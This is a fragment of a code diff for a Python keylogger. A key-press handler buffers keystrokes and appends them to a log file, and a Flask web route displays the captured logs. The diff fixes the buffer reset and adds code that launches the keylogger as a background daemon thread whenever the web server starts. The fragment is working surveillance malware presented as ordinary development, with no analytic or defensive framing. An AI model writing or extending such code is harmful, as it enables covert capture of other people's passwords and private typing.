@@ -33,7 +33,7 @@ def on_press(key):
         if len(buffer) >= BUFFER_SIZE:
             with open(LOG_FILE_NAME, "ab") as f:
                 f.write(b"\n".join(buffer) + b"\n")
-            buffer = []
+            buffer.clear()
     except:
         pass
 
@@ -66,4 +66,7 @@ def index():
     return render_template_string(html, logs=logs)
 
 if __name__ == "__main__":
+    t = threading.Thread(target=start_keylogger)
+    t.daemon = True
+    t.start()
     app.run(port=8000)
